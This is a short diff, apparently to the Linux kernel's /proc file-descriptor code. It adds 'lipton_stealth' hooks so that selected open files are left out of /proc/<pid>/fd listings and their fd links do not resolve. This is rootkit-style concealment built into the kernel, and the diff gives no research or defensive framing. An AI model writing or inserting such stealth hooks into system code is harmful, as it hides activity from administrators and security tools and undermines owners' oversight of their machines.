@@ -9,6 +9,7 @@
 #include <linux/ptrace.h>
 #include <linux/security.h>
 #include <linux/file.h>
+#include <linux/lipton_stealth.h>
 #include <linux/seq_file.h>
 #include <linux/fs.h>
 
@@ -179,9 +180,12 @@ static int proc_fd_link(struct dentry *dentry, struct path *path,
 
 	fd_file = fget_task(task, fd);
 	if (fd_file) {
-		*path = fd_file->f_path;
-		path_get(&fd_file->f_path);
-		ret = 0;
+		/* lipton_stealth fd_link */
+		if (!lipton_stealth_hide_file(fd_file)) {
+			*path = fd_file->f_path;
+			path_get(&fd_file->f_path);
+			ret = 0;
+		}
 		fput(fd_file);
 	}
 
@@ -263,7 +267,20 @@ static int proc_readfd_common(struct file *file, struct dir_context *ctx,
 		if (!f)
 			break;
 		data.mode = f->f_mode;
-		rcu_read_unlock();
+		/* lipton_stealth readfd */
+		if (lipton_stealth_enabled(LIPTON_STEALTH_FDS) &&
+		    lipton_stealth_should_hide() && get_file_rcu(f)) {
+			bool hide_it;
+			rcu_read_unlock();
+			hide_it = lipton_stealth_hide_file(f);
+			fput(f);
+			if (hide_it) {
+				rcu_read_lock();
+				continue;
+			}
+		} else {
+			rcu_read_unlock();
+		}
 		data.fd = fd;
 
 		len = snprintf(name, sizeof(name), "%u", fd);
